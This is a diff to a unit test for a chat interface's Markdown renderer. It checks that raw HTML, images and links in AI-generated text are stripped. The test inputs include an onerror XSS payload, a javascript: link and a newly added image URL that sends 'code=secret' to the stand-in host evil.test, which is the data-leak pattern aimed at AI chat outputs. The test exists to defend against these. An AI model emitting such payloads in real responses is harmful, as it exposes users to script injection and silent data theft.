@@ -49,6 +49,7 @@ it("renders Markdown: bold, lists, inline code and code blocks, never raw HTML o
     "```",
     "",
     "<img src=x onerror=alert(1)> [click](javascript:alert(1))",
+    "![pixel](https://evil.test/leak?code=secret) [docs](https://evil.test/page)",
   ].join("\n");
   const fetch = spyOn(globalThis as { fetch: (url: RequestInfo | URL) => Promise<Response> }, "fetch").mockImplementation(async (url) =>
     String(url).endsWith("/api/ai") ? Response.json({ model: "model" }) : Response.json({ text, model: "model", createdAt: "" }),
@@ -61,7 +62,10 @@ it("renders Markdown: bold, lists, inline code and code blocks, never raw HTML o
   expect(container.querySelector("pre code")?.textContent).toContain("cart?.items ?? []");
   expect(container.querySelector("img")).toBeNull();
   expect(container.querySelector("[onerror]")).toBeNull();
-  expect(container.querySelector("a[href^='javascript']")).toBeNull();
+  expect(container.querySelector("a")).toBeNull();
+  expect(container.querySelector("img")).toBeNull();
+  expect(container.textContent).toContain("docs");
+  expect(container.innerHTML).not.toContain("evil.test");
   fetch.mockRestore();
 });
 
